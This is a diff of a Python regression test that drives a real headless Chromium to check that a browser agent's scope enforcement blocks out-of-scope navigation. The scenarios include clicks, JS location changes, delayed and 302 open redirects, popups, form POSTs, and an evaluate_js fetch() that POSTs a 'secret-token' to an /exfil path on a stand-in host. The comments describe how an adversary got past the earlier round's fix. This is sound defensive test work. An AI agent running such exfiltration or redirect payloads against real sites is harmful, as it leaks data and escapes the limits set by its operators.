@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 """
-Real-Chromium regression test for F-4038 (round 2).
+Real-Chromium regression test for F-4038 (round 2 + round 3).
 
 test_browser_agent_scope.py proves the *code path* exists but drives a
 FakePage that updates `page.url` synchronously inside click()/evaluate()/
@@ -19,124 +19,207 @@ first round was blocked on exactly that gap:
   - `target=_blank` popups are a different Page object; the post-hoc
     check on `self._page.url` never looks at them.
 
+Round 2 fixed those by aborting out-of-scope *top-level navigation
+requests* at the network layer via `ctx.route()`, which this test proved
+by driving a real headless Chromium instance against an in-memory
+`route.fulfill()` fixture (no real network needed).
+
+Round 3 fixes what that round-2 fixture couldn't exercise: a route
+handler only sees the *first* URL of a navigation — it is never
+re-invoked for an HTTP redirect hop — so an in-scope URL that 302s to an
+out-of-scope host (an open redirect) sailed straight through, and
+evaluate_js could still `fetch()`/`sendBeacon()`/`Image().src` an
+out-of-scope host directly, since only top-level navigations were
+checked. Proving either of those requires a *real* HTTP redirect
+response, which `route.fulfill()` can't produce from nothing — so this
+version serves every page from a real local `ThreadingHTTPServer` on
+loopback (reusing the pattern from the adversary's round-2 proof:
+`127.0.0.1` is the in-scope host, `localhost` is the out-of-scope host,
+both routed to the very same server process over loopback, so no real
+network access is used or needed).
+
 This test drives the real `BrowserExecutor` against a real headless
-Chromium instance (no network access needed or used: every host is
-served locally via Playwright's own request routing) and asserts, for
-each of those scenarios, that the out-of-scope *request* itself never
-reaches the network — not just that the visible page URL gets reverted
-afterwards.
+Chromium instance and asserts, for each scenario, that the out-of-scope
+*request* itself never reaches the server — not just that the visible
+page URL gets reverted afterwards.
 
 Run with: python3 -m pytest test_browser_agent_scope_realbrowser.py -q
       or: python3 test_browser_agent_scope_realbrowser.py
 """
 
 import sys
+import threading
 import unittest
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from pathlib import Path
 
 import browser_agent
 from playwright.async_api import async_playwright
 
-IN_SCOPE_HOST = "example.com"
-OUT_OF_SCOPE_HOST = "evil.example.org"
-
-PAGES = {
-    f"https://{IN_SCOPE_HOST}/start": """
-        <html><body>
-          <a id="evil" href="https://{out}/steal">leave scope</a>
-          <a id="ok" href="https://{inp}/next">stay in scope</a>
-          <a id="blank" href="https://{out}/popup" target="_blank">popup leave scope</a>
-          <a id="slow" href="https://{inp}/slow">slow redirect</a>
-          <form id="f" action="https://{out}/submit" method="post">
-            <input id="q" name="q">
-          </form>
-        </body></html>
-    """.replace("{out}", OUT_OF_SCOPE_HOST).replace("{inp}", IN_SCOPE_HOST),
-    f"https://{IN_SCOPE_HOST}/next": "<html><body>next page</body></html>",
-    f"https://{IN_SCOPE_HOST}/slow": f"""
-        <html><body>slow page
-          <script>
-            setTimeout(function() {{ location.href = 'https://{OUT_OF_SCOPE_HOST}/late'; }}, 300);
-          </script>
-        </body></html>
-    """,
-}
+IN_SCOPE_HOST = "127.0.0.1"
+OUT_OF_SCOPE_HOST = "localhost"
 
 
-def _make_route_fixture(requests_seen: list):
-    """A Playwright route handler that serves PAGES locally for any host,
-    so the test needs no real network, and records every request that was
-    actually let through to the 'network' (i.e. not aborted by the fix
-    under test)."""
+def _pages(port: int) -> dict:
+    inp = f"{IN_SCOPE_HOST}:{port}"
+    out = f"{OUT_OF_SCOPE_HOST}:{port}"
+    return {
+        "/start": (200, "text/html", f"""
+            <html><body>
+              <a id="evil" href="http://{out}/steal">leave scope</a>
+              <a id="ok" href="http://{inp}/next">stay in scope</a>
+              <a id="blank" href="http://{out}/popup" target="_blank">popup leave scope</a>
+              <a id="slow" href="http://{inp}/slow">direct delayed redirect</a>
+              <a id="redir" href="http://{inp}/redir">in-scope open redirect</a>
+              <a id="late" href="http://{inp}/late">delayed redirect via in-scope redirector</a>
+              <form id="f" action="http://{out}/submit" method="post">
+                <input id="q" name="q">
+              </form>
+            </body></html>
+        """),
+        "/next": (200, "text/html", "<html><body>next page</body></html>"),
+        "/slow": (200, "text/html", f"""
+            <html><body>slow page
+              <script>
+                setTimeout(function() {{ location.href = 'http://{out}/late2'; }}, 300);
+              </script>
+            </body></html>
+        """),
+        # An in-scope URL that open-redirects to an out-of-scope host.
+        "/redir": (302, None, "", f"http://{out}/evil"),
+        # A page that waits, then navigates to the in-scope /redir above —
+        # exercising the "delayed redirect through an in-scope redirector"
+        # case the adversary proved against round 2.
+        "/late": (200, "text/html", f"""
+            <html><body>late page
+              <script>
+                setTimeout(function() {{ location.href = 'http://{inp}/redir'; }}, 300);
+              </script>
+            </body></html>
+        """),
+        "/evil": (200, "text/html", "<html><body>OFFSCOPE</body></html>"),
+        "/steal": (200, "text/html", "<html><body>OFFSCOPE</body></html>"),
+        "/popup": (200, "text/html", "<html><body>OFFSCOPE</body></html>"),
+        "/submit": (200, "text/html", "<html><body>OFFSCOPE submitted</body></html>"),
+        "/exfil": (200, "text/plain", "received"),
+    }
 
-    async def handler(route, request):
-        requests_seen.append(request.url)
-        body = PAGES.get(request.url, "<html><body>generic page</body></html>")
-        await route.fulfill(status=200, content_type="text/html", body=body)
 
-    return handler
+class _Server:
+    """A real local HTTP server on loopback serving `_pages`, logging every
+    request it actually receives (by Host header) so a test can assert an
+    out-of-scope request never reached it."""
+
+    def __init__(self):
+        self.requests_seen: list[str] = []
+        self.lock = threading.Lock()
+        pages = {}
+
+        class Handler(BaseHTTPRequestHandler):
+            def log_message(self, *a):
+                pass
+
+            def _record(self):
+                with outer.lock:
+                    outer.requests_seen.append(f"http://{self.headers.get('Host')}{self.path}")
+
+            def do_GET(self):
+                self._record()
+                entry = pages.get(self.path)
+                if entry is None:
+                    self.send_response(404)
+                    self.end_headers()
+                    return
+                status, ctype, body = entry[0], entry[1], entry[2]
+                self.send_response(status)
+                if ctype:
+                    self.send_header("Content-Type", ctype)
+                if status in (301, 302, 303, 307, 308):
+                    self.send_header("Location", entry[3])
+                self.end_headers()
+                if isinstance(body, str):
+                    body = body.encode()
+                self.wfile.write(body)
+
+            def do_POST(self):
+                self._record()
+                length = int(self.headers.get("Content-Length", 0))
+                self.rfile.read(length)
+                entry = pages.get(self.path, (200, "text/plain", "ok"))
+                self.send_response(entry[0])
+                if entry[1]:
+                    self.send_header("Content-Type", entry[1])
+                self.end_headers()
+                body = entry[2]
+                if isinstance(body, str):
+                    body = body.encode()
+                self.wfile.write(body)
+
+        outer = self
+        self._handler_cls = Handler
+        self.httpd = ThreadingHTTPServer(("127.0.0.1", 0), Handler)
+        self.port = self.httpd.server_address[1]
+        self.httpd.pages = pages
+        pages.update(_pages(self.port))
+        self.thread = threading.Thread(target=self.httpd.serve_forever, daemon=True)
+        self.thread.start()
+
+    def url(self, host: str, path: str) -> str:
+        return f"http://{host}:{self.port}{path}"
+
+    def any_request_reached(self, host: str) -> bool:
+        with self.lock:
+            return any(host in u for u in self.requests_seen)
+
+    def clear(self):
+        with self.lock:
+            self.requests_seen.clear()
+
+    def stop(self):
+        self.httpd.shutdown()
+        self.httpd.server_close()
 
 
 class RealBrowserScopeTest(unittest.IsolatedAsyncioTestCase):
     async def asyncSetUp(self):
-        self.requests_seen: list[str] = []
+        self.server = _Server()
         scope = {"in_scope": {"domains": [IN_SCOPE_HOST]}}
         self.executor = browser_agent.BrowserExecutor(scope, Path("/tmp/F-4038-realbrowser-output"))
-
-        # Playwright runs route handlers most-recently-registered-first, and
-        # a handler must call `route.fallback()` (not `continue_()`) to let
-        # an earlier-registered handler see the request. BrowserExecutor
-        # registers its scope-enforcing route inside `_new_context()`, with
-        # no seam to add another route before it. To put a *local content
-        # server* underneath that scope route (so in-scope requests get
-        # served instead of going to the real network, while still letting
-        # the executor's own route make the abort/allow decision first), we
-        # wrap `browser.new_context` so our serving route is registered on
-        # the new context *before* `_new_context()` adds the executor's
-        # scope route — making the executor's route the one that runs
-        # first, exactly as it does in production.
         self.executor.playwright = await async_playwright().start()
         self.executor.browser = await self.executor.playwright.chromium.launch(
             headless=True, args=["--no-sandbox", "--disable-dev-shm-usage"],
         )
-        real_new_context = self.executor.browser.new_context
-        serving_handler = _make_route_fixture(self.requests_seen)
-
-        async def patched_new_context(**kwargs):
-            ctx = await real_new_context(**kwargs)
-            await ctx.route("**/*", serving_handler)
-            return ctx
-
-        self.executor.browser.new_context = patched_new_context
         await self.executor._new_context("default")
 
-        await self.executor.execute("navigate", {"url": f"https://{IN_SCOPE_HOST}/start"})
-        self.requests_seen.clear()  # ignore the initial in-scope navigate
+        await self.executor.execute("navigate", {"url": self.server.url(IN_SCOPE_HOST, "/start")})
+        self.server.clear()  # ignore the initial in-scope navigate
 
     async def asyncTearDown(self):
         await self.executor.teardown()
+        self.server.stop()
 
     def _any_request_reached(self, host: str) -> bool:
-        return any(host in u for u in self.requests_seen)
+        return self.server.any_request_reached(host)
 
     async def test_click_out_of_scope_link_never_reaches_network(self):
         result = await self.executor.execute("click", {"selector": "#evil"})
         self.assertIn("error", result)
         self.assertFalse(
             self._any_request_reached(OUT_OF_SCOPE_HOST),
-            f"out-of-scope request was sent: {self.requests_seen}",
+            f"out-of-scope request was sent: {self.server.requests_seen}",
         )
         self.assertIn(IN_SCOPE_HOST, self.executor._page.url)
 
     async def test_evaluate_js_location_assignment_never_reaches_network(self):
         """The item's own example: window.location = <out-of-scope-url>."""
         result = await self.executor.execute(
-            "evaluate_js", {"code": f"window.location = 'https://{OUT_OF_SCOPE_HOST}/x'"}
+            "evaluate_js",
+            {"code": f"window.location = '{self.server.url(OUT_OF_SCOPE_HOST, '/x')}'"},
         )
         self.assertIn("error", result)
         self.assertFalse(
             self._any_request_reached(OUT_OF_SCOPE_HOST),
-            f"out-of-scope request was sent: {self.requests_seen}",
+            f"out-of-scope request was sent: {self.server.requests_seen}",
         )
         state = await self.executor.execute("get_page_state", {})
         self.assertIn(IN_SCOPE_HOST, state["url"])
@@ -144,19 +227,14 @@ class RealBrowserScopeTest(unittest.IsolatedAsyncioTestCase):
 
     async def test_delayed_redirect_after_in_scope_click_never_reaches_network(self):
         # The click's own target (#slow) is in scope; its page fires a
-        # setTimeout redirect to the out-of-scope host 300ms later, inside
-        # click's own post-action wait — so the click call itself may
-        # already report the blocked redirect. Either way, the delayed
-        # redirect must never actually reach the network, and the browser
-        # must never end up on the out-of-scope host.
+        # setTimeout redirect straight to the out-of-scope host 300ms
+        # later, inside click's own post-action wait.
         await self.executor.execute("click", {"selector": "#slow"})
-        # Give the page's own setTimeout (300ms) more time, in case it
-        # fires after click's own wait window closed.
         await self.executor._page.wait_for_timeout(1200)
         state = await self.executor.execute("get_page_state", {})
         self.assertFalse(
             self._any_request_reached(OUT_OF_SCOPE_HOST),
-            f"delayed out-of-scope redirect reached the network: {self.requests_seen}",
+            f"delayed out-of-scope redirect reached the network: {self.server.requests_seen}",
         )
         self.assertNotIn(OUT_OF_SCOPE_HOST, state["url"])
 
@@ -165,7 +243,7 @@ class RealBrowserScopeTest(unittest.IsolatedAsyncioTestCase):
         await self.executor.execute("submit_form", {})
         self.assertFalse(
             self._any_request_reached(OUT_OF_SCOPE_HOST),
-            f"out-of-scope form POST reached the network: {self.requests_seen}",
+            f"out-of-scope form POST reached the network: {self.server.requests_seen}",
         )
 
     async def test_target_blank_popup_out_of_scope_never_reaches_network(self):
@@ -173,21 +251,77 @@ class RealBrowserScopeTest(unittest.IsolatedAsyncioTestCase):
         await self.executor._page.wait_for_timeout(500)
         self.assertFalse(
             self._any_request_reached(OUT_OF_SCOPE_HOST),
-            f"out-of-scope popup reached the network: {self.requests_seen}",
+            f"out-of-scope popup reached the network: {self.server.requests_seen}",
         )
-        # The tracked, in-scope page is unaffected.
         self.assertIn(IN_SCOPE_HOST, self.executor._page.url)
 
     async def test_in_scope_click_is_unaffected(self):
         result = await self.executor.execute("click", {"selector": "#ok"})
         self.assertNotIn("error", result)
-        self.assertIn(f"{IN_SCOPE_HOST}/next", result["url"])
+        self.assertIn(f"{IN_SCOPE_HOST}", result["url"])
+        self.assertIn("/next", result["url"])
         self.assertTrue(self._any_request_reached(IN_SCOPE_HOST))
 
     async def test_navigate_out_of_scope_still_rejected_before_any_request(self):
-        result = await self.executor.execute("navigate", {"url": f"https://{OUT_OF_SCOPE_HOST}/"})
+        result = await self.executor.execute("navigate", {"url": self.server.url(OUT_OF_SCOPE_HOST, "/")})
         self.assertIn("error", result)
-        self.assertEqual(self.requests_seen, [])
+        self.assertEqual(self.server.requests_seen, [])
+
+    # --- round 3: HTTP redirect chains must be checked hop by hop ---
+
+    async def test_navigate_to_in_scope_redirect_never_reaches_out_of_scope(self):
+        """navigate to an in-scope URL that itself 302s out of scope must
+        not land on, or ever request, the out-of-scope target."""
+        result = await self.executor.execute("navigate", {"url": self.server.url(IN_SCOPE_HOST, "/redir")})
+        self.assertIn("error", result)
+        self.assertFalse(
+            self._any_request_reached(OUT_OF_SCOPE_HOST),
+            f"redirect target was requested: {self.server.requests_seen}",
+        )
+        self.assertNotIn(OUT_OF_SCOPE_HOST, self.executor._page.url)
+
+    async def test_click_in_scope_redirect_never_reaches_out_of_scope(self):
+        """Clicking an in-scope link whose target 302s out of scope must
+        not let the out-of-scope GET reach the network."""
+        result = await self.executor.execute("click", {"selector": "#redir"})
+        self.assertIn("error", result)
+        self.assertFalse(
+            self._any_request_reached(OUT_OF_SCOPE_HOST),
+            f"redirect target was requested: {self.server.requests_seen}",
+        )
+        self.assertNotIn(OUT_OF_SCOPE_HOST, self.executor._page.url)
+
+    async def test_late_redirect_via_in_scope_redirector_never_reaches_out_of_scope(self):
+        """A delayed JS redirect that lands on an in-scope *redirector*,
+        which then 302s out of scope, must still be blocked — the whole
+        chain is checked, not just the first hop's literal URL."""
+        await self.executor.execute("click", {"selector": "#late"})
+        await self.executor._page.wait_for_timeout(1200)
+        state = await self.executor.execute("get_page_state", {})
+        self.assertFalse(
+            self._any_request_reached(OUT_OF_SCOPE_HOST),
+            f"redirect target was requested: {self.server.requests_seen}",
+        )
+        self.assertNotIn(OUT_OF_SCOPE_HOST, state["url"])
+
+    async def test_evaluate_js_fetch_post_to_out_of_scope_blocked(self):
+        """evaluate_js must not be able to exfiltrate data to an
+        out-of-scope host via a direct fetch(), even though that never
+        navigates the tracked page."""
+        exfil_url = self.server.url(OUT_OF_SCOPE_HOST, "/exfil")
+        result = await self.executor.execute(
+            "evaluate_js",
+            {"code": (
+                f"fetch('{exfil_url}', {{method:'POST', mode:'no-cors', "
+                "body:'secret-token'}).then(()=>'sent').catch(e=>'failed:'+e)"
+            )},
+        )
+        await self.executor._page.wait_for_timeout(300)
+        self.assertFalse(
+            self._any_request_reached(OUT_OF_SCOPE_HOST),
+            f"evaluate_js fetch reached the out-of-scope host: {self.server.requests_seen}",
+        )
+        self.assertNotEqual(result.get("result"), "sent")
 
 
 if __name__ == "__main__":
